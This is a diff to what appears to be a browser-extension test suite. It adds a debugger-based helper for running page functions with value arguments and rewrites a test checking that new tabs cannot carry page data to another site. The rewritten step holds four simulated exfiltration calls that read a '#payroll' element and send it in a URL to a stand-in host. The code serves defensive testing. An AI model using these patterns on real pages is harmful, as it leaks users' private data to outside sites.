@@ -40,6 +40,21 @@ const gesture = (tab, expression) =>
     tab,
     expression,
   );
+// The same for a function, with its arguments passed as values (Runtime.callFunctionOn), so
+// no value is spliced into script text.
+const gestureWith = (tab, func, ...args) =>
+  agent.call(
+    async (id, f, a) => {
+      const target = { tabId: id };
+      const page = await chrome.debugger.sendCommand(target, "Runtime.evaluate", { expression: "globalThis" });
+      const out = await chrome.debugger.sendCommand(target, "Runtime.callFunctionOn", { objectId: page.result.objectId, functionDeclaration: f, arguments: a.map((value) => ({ value })), awaitPromise: true, returnByValue: true, userGesture: true });
+      if (out.exceptionDetails) throw new Error(out.exceptionDetails.exception?.description || out.exceptionDetails.text);
+      return out.result.value;
+    },
+    tab,
+    String(func),
+    args,
+  );
 const tabs = () => agent.call(async () => (await chrome.tabs.query({})).map((t) => t.id));
 const read = (tab, func) => agent.call(async (id, f) => (await chrome.scripting.executeScript({ target: { tabId: id }, func: new Function(`return (${f})()`) }))[0].result, tab, String(func));
 const held = () => guard.call(() => [...guarded].filter(([, e]) => !e.pending).map(([id, e]) => ({ id, opener: e.opener })));
@@ -275,11 +290,16 @@ try {
   await sleep(SETTLE);
   await step("only these sites: a new tab cannot carry the page to another site", async () => {
     hits.length = 0;
-    const secret = "encodeURIComponent(document.querySelector('#payroll').innerText)";
-    await gesture(tab, `void window.open(${JSON.stringify(OTHER)} + 'leak?d=' + ${secret})`);
-    await gesture(tab, `void window.open(${JSON.stringify(OTHER)} + 'leak2?d=' + ${secret}, '_blank', 'noopener')`);
-    await gesture(tab, `void window.open(${JSON.stringify(OTHER)} + 'leak3?d=' + ${secret}, 'p', 'popup')`);
-    await gesture(tab, `(() => { const a = document.createElement('a'); a.href = ${JSON.stringify(OTHER)} + 'leak4?d=' + ${secret}; a.target = '_blank'; document.body.append(a); a.click(); })()`);
+    await gestureWith(tab, (to) => void window.open(to + "leak?d=" + encodeURIComponent(document.querySelector("#payroll").innerText)), OTHER);
+    await gestureWith(tab, (to) => void window.open(to + "leak2?d=" + encodeURIComponent(document.querySelector("#payroll").innerText), "_blank", "noopener"), OTHER);
+    await gestureWith(tab, (to) => void window.open(to + "leak3?d=" + encodeURIComponent(document.querySelector("#payroll").innerText), "p", "popup"), OTHER);
+    await gestureWith(tab, (to) => {
+      const a = document.createElement("a");
+      a.href = to + "leak4?d=" + encodeURIComponent(document.querySelector("#payroll").innerText);
+      a.target = "_blank";
+      document.body.append(a);
+      a.click();
+    }, OTHER);
     await sleep(SETTLE);
     assert.deepEqual(hits.filter((h) => h.includes("other.test")), [], "something reached the other site");
   });
